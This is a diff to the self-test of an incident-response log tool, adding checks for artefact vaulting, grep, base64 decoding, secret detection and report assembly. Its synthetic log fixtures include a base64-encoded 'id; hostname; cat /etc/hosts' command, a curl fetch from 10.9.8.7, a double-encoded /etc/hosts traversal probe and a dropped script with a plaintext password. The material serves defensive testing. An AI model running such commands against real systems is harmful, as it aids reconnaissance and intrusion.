@@ -42,9 +42,9 @@ def main():
         for i in range(8):
             add("web-req", f"GET /probe?id={i}", status=404, nbytes=99)
         add("web-req", "GET /probe?id=8&q=%252Fetc%252Fhosts", status=200, nbytes=45000)  # modal outlier + bulk pull + double-encoded URL
-        add("exec-shell", "echo payload | base64 -d", status=200, nbytes=300, session="S002", decoded="curl http://10.9.8.7/p")
-        add("file-write", "write drop.sh", status=200, nbytes=200, session="S002")
-        add("exec-shell", "cat /etc/hosts # hit target.internal.local:8443 and benign.local 200", status=200, nbytes=500, session="S002", custom_tag="preserved_field")
+        add("exec-shell", "echo aWQ7IGhvc3RuYW1lOyBjYXQgL2V0Yy9ob3N0cw== | base64 -d", status=200, nbytes=300, session="S002", decoded="curl http://10.9.8.7/p")
+        add("file-write", "GET /ub/mike/2fa/www-ttalloc-tools.V2/export-tt-databases write drop.sh", status=200, nbytes=200, session="S002")
+        add("exec-shell", "cat /etc/hosts # hit target.internal.local:8443 and benign.local 200", status=200, nbytes=500, session="S002", custom_tag="preserved_field", ua="Mozilla/5.0 (Windows NT 10.0; Win64; x64) CustomMarker/9.9")
         # Multi-line raw log record (ln..ln_end) to test RAW_VERIFIED across spans
         raw_lines.append("R00013 extra_multiline_detail_token_xyz")
         rows[-1]["ln_end"] = len(raw_lines)
@@ -71,7 +71,9 @@ def main():
         assert manifest["runs_detected"] == 1 and manifest["total_records"] == len(rows) and manifest["median_record_bytes"] > 0
         c01 = os.path.join(ir_dir, "chunks", manifest["chunks"][0]["file"])
         with open(c01, encoding="utf-8") as fh:
-            assert "preserved_field" in fh.read(), "compact() dropped custom ledger field"
+            c01_txt = fh.read()
+            assert "preserved_field" in c01_txt, "compact() dropped custom ledger field"
+            assert "CustomMarker/9.9" in c01_txt, "compact() silently truncated User-Agent at 32 chars"
         # Verify --tier-field produces unified manifest with prefixed run_ids matching runs.json
         tier_out = os.path.join(tmp, "chunks_tiered")
         run_tool("chunk_ledger.py", ["--tier-field", "session", "--tier-cap", "S001=5", "--out", tier_out], tmp)
@@ -103,11 +105,14 @@ def main():
         assert f"records: {len(rows)}" in run_tool("ir.py", ["stats"], tmp).stdout
 
         arts_dir = os.path.join(ir_dir, "artefacts")
-        q_txt = run_tool("ir.py", ["vault", "put", "--name", "drop.sh", "--rec", "R00011"], tmp, stdin_bytes=b"#!/bin/sh\necho hi dc02.internal.corp:389\n").stdout
+        q_txt = run_tool("ir.py", ["vault", "put", "--name", "drop.sh", "--rec", "R00011"], tmp, stdin_bytes=b"#!/bin/sh\npassword=SuperSecret99!\npwd = os.getcwd()\npassword = args.password\necho hi dc02.internal.corp:389\n").stdout
         assert "text/txt" in q_txt and "stored" in q_txt
         # Re-inserting same bytes deduplicates and merges record IDs
-        q_dup = run_tool("ir.py", ["vault", "put", "--name", "drop.sh", "--rec", "R00012"], tmp, stdin_bytes=b"#!/bin/sh\necho hi dc02.internal.corp:389\n").stdout
+        q_dup = run_tool("ir.py", ["vault", "put", "--name", "drop.sh", "--rec", "R00012"], tmp, stdin_bytes=b"#!/bin/sh\npassword=SuperSecret99!\npwd = os.getcwd()\npassword = args.password\necho hi dc02.internal.corp:389\n").stdout
         assert "deduped" in q_dup
+        # Different payload with colliding name auto-suffixes cleanly
+        q_col = run_tool("ir.py", ["vault", "put", "--name", "drop.sh", "--rec", "R00012"], tmp, stdin_bytes=b"#!/bin/sh\necho variant2\n").stdout
+        assert "collision" in q_col and "drop__" in q_col, q_col
         # Text artefacts are directly SQL-queryable in vault.sqlite
         import sqlite3
         conn = sqlite3.connect(os.path.join(arts_dir, "vault.sqlite"))
@@ -116,7 +121,20 @@ def main():
             assert hit and hit[0] == "drop.sh", "SQL content search on vault.sqlite failed"
         finally:
             conn.close()
-        assert "echo hi" in run_tool("ir.py", ["vault", "read", "drop.sh"], tmp).stdout
+        # vault read supports full text, --range, --grep (unmasked so analysts see exact evidence)
+        rd_full = run_tool("ir.py", ["vault", "read", "drop.sh"], tmp).stdout
+        assert "echo hi" in rd_full and "SuperSecret99!" in rd_full and "os.getcwd()" in rd_full, rd_full
+        rd_rg = run_tool("ir.py", ["vault", "read", "drop.sh", "--range", "4:5", "--grep", "dc02"], tmp).stdout
+        assert "L0005:" in rd_rg and "dc02.internal.corp" in rd_rg, rd_rg
+        # ir.py vault grep searches all vaulted text artefacts
+        vgr = run_tool("ir.py", ["vault", "grep", "password|dc02"], tmp).stdout
+        assert "drop.sh L0002" in vgr and "SuperSecret99!" in vgr and "dc02.internal.corp" in vgr, vgr
+        # ir.py grep searches vault.sqlite text by default and does NOT cry wolf on long plain URL paths
+        vgrep = run_tool("ir.py", ["grep", "dc02\\.internal\\.corp"], tmp).stdout
+        assert "VAULT " in vgrep and "vault=1" in vgrep and "encoded_blob_events=" not in vgrep, vgrep
+        # ir.py decode decodes base64 payloads directly
+        dec_out = run_tool("ir.py", ["decode", "R00010"], tmp).stdout
+        assert "id; hostname; cat /etc/hosts" in dec_out, dec_out
         png_bytes = b"\x89PNG\r\n\x1a\n" + b"\x00" * 24
         elf_bytes = b"\x7fELF\x02\x01\x01\x00" + b"\x00" * 24
         assert "image/png" in run_tool("ir.py", ["vault", "put", "--name", "lure", "--rec", "R00011"], tmp, stdin_bytes=png_bytes).stdout
@@ -129,6 +147,10 @@ def main():
         run_tool("ir.py", ["vault", "export", "lure", "--out", nested_out], tmp)
         assert os.path.exists(nested_out)
         assert "drop.sh" in run_tool("ir.py", ["vault", "list", "drop"], tmp).stdout
+        vlim = run_tool("ir.py", ["vault", "list", "--limit", "1"], tmp).stdout
+        assert "showing 1; pass --limit 0" in vlim, vlim
+        rlim = run_tool("ir.py", ["rec", "-u", "R00009", "--limit", "12"], tmp).stdout
+        assert "[truncated: showed 12/" in rlim, rlim
         # Read-only ir.py sql over events + attached vault.artefacts
         schema_out = run_tool("ir.py", ["sql", "--schema"], tmp).stdout
         assert "[main.events]" in schema_out and "[vault.artefacts]" in schema_out, schema_out
@@ -142,7 +164,9 @@ def main():
         slice_sql = run_tool("ir.py", ["sql", "--chunk", c01, "SELECT COUNT(*) AS n FROM slice"], tmp).stdout
         assert str(len(rows)) in slice_sql.splitlines(), slice_sql
         bad_col = run_tool("ir.py", ["sql", "SELECT url FROM events LIMIT 1"], tmp, expect_ok=False)
-        assert "json_extract(raw_json, '$.url')" in bad_col.stderr, bad_col.stderr
+        assert "json_extract(raw_json, '$.url')" in bad_col.stderr and "events columns:" in bad_col.stderr and "raw_json extra keys:" in bad_col.stderr, bad_col.stderr
+        bad_tbl = run_tool("ir.py", ["sql", "SELECT * FROM records LIMIT 1"], tmp, expect_ok=False)
+        assert "events columns:" in bad_tbl.stderr and "vault.artefacts columns:" in bad_tbl.stderr, bad_tbl.stderr
         run_tool("ir.py", ["sql", "DELETE FROM events"], tmp, expect_ok=False)
 
         # 3. Findings verification, --chunk coverage gate, idempotent --append-evidence, digest/leads/conflicts
@@ -166,6 +190,8 @@ def main():
                 "## Leads\n- Trace `10.9.8.7` across firewall logs.\n"
             )
         run_tool("ir.py", ["verify", f1, "--chunk", c01, "--min-coverage", "0.9", "--min-explicit", "3"], tmp)
+        run_tool("ir.py", ["verify", f1, "--chunk", c01, "--min-coverage", "0.9", "--min-explicit", "0.3"], tmp)
+        run_tool("ir.py", ["verify", f1, "--chunk", c01, "--min-coverage", "0.9", "--min-explicit", "0.9"], tmp, expect_ok=False)
         miss_res = run_tool("ir.py", ["verify", f1, "--chunk", os.path.join(tmp, "no_such_chunk.jsonl")], tmp, expect_ok=False)
         assert "FAIL: chunk file not found" in miss_res.stderr and "Traceback" not in miss_res.stderr, miss_res.stderr
         weak = os.path.join(ir_dir, "findings", "weak.md")
@@ -181,13 +207,28 @@ def main():
             fh.write("# Case Facts\n- **F0001** (IT-ops, 2026-01-02): `192.0.2.5` is external.\n")
         assert "CASE FACT" in run_tool("ir.py", ["rec", "F0001"], tmp).stdout
         with open(rep, "w", encoding="utf-8") as fh:
-            fh.write("# Report\nConfirmed outlier at R00009 (corroborated by F0001).\n")
-        run_tool("ir.py", ["verify", rep, "--append-evidence"], tmp)
-        run_tool("ir.py", ["verify", rep, "--append-evidence"], tmp)
+            fh.write("# Report\nConfirmed outlier at R00009 (corroborated by F0001; password=[secret-withheld]).\n")
+        run_tool("ir.py", ["verify", rep, "--check-vault", "--check-secrets", "--append-evidence"], tmp)
+        run_tool("ir.py", ["verify", rep, "--check-vault", "--check-secrets", "--append-evidence"], tmp)
         with open(rep, encoding="utf-8") as fh:
             rep_txt = fh.read()
             assert rep_txt.count("## Evidence Appendix (Auto-Verified)") == 1, "--append-evidence duplicated"
             assert "Case Facts (Operator-Supplied)" in rep_txt and "F0001" in rep_txt
+        # --check-vault catches fabricated slice-prefixed vault name; --check-secrets catches cleartext password
+        bad_gate = os.path.join(ir_dir, "bad_gate.md")
+        with open(bad_gate, "w", encoding="utf-8") as fh:
+            fh.write("Cited R00001 and `c01_fake_blob.sh` with password=SuperSecret99!\n")
+        run_tool("ir.py", ["verify", bad_gate, "--check-vault"], tmp, expect_ok=False)
+        run_tool("ir.py", ["verify", bad_gate, "--check-secrets"], tmp, expect_ok=False)
+        os.remove(bad_gate)
+        # ir.py assemble merges sections/NN_*.md deterministically and strips embedded appendix
+        sec_dir = os.path.join(ir_dir, "sections")
+        os.makedirs(sec_dir, exist_ok=True)
+        with open(os.path.join(sec_dir, "01_exec.md"), "w", encoding="utf-8") as fh:
+            fh.write("## 1. Executive Summary\nSaw R00009.\n\n---\n\n## Evidence Appendix (Auto-Verified)\n- stale\n")
+        asm_out = run_tool("ir.py", ["assemble", "--title", "Selftest Report", "--expect", "1"], tmp).stdout
+        assert "assembled" in asm_out and "WARN: stripping embedded Evidence Appendix" in asm_out, asm_out
+        assert "Selftest Report" in open(rep, encoding="utf-8").read() and "## Evidence Appendix" not in open(rep, encoding="utf-8").read()
         bad_f = os.path.join(ir_dir, "bad_f.md")
         with open(bad_f, "w", encoding="utf-8") as fh:
             fh.write("Claim R00001 and F9999.\n")
@@ -204,8 +245,10 @@ def main():
         run_tool("rollup_tables.py", ["--pattern", "drops=drop\\.sh"], tmp)
         with open(os.path.join(ir_dir, "rollup.json"), encoding="utf-8") as fh:
             rollup = json.load(fh)
-        assert rollup["counts"]["bulk_pulls"] == 1 and rollup["counts"]["drops"] == 1
-        assert rollup["decoded_sources"] == 2
+        assert rollup["counts"]["bulk_pulls"] == 1 and rollup["counts"]["drops"] == 1 and rollup["counts"]["slices"] == 1
+        assert rollup["decoded_sources"] == 3
+        for reg in ("vault_artefacts.csv", "slice_index.csv", "written_paths.csv", "read_paths.csv", "accounts_touched.csv"):
+            assert os.path.exists(os.path.join(ir_dir, "tables", reg)), f"missing register: {reg}"
         assert "10.9.8.7" in rollup["encoded_only_targets"] and "dc02.internal.corp" in rollup["encoded_only_targets"]
         with open(os.path.join(ir_dir, "tables", "targets.csv"), encoding="utf-8") as fh:
             tcsv = fh.read()
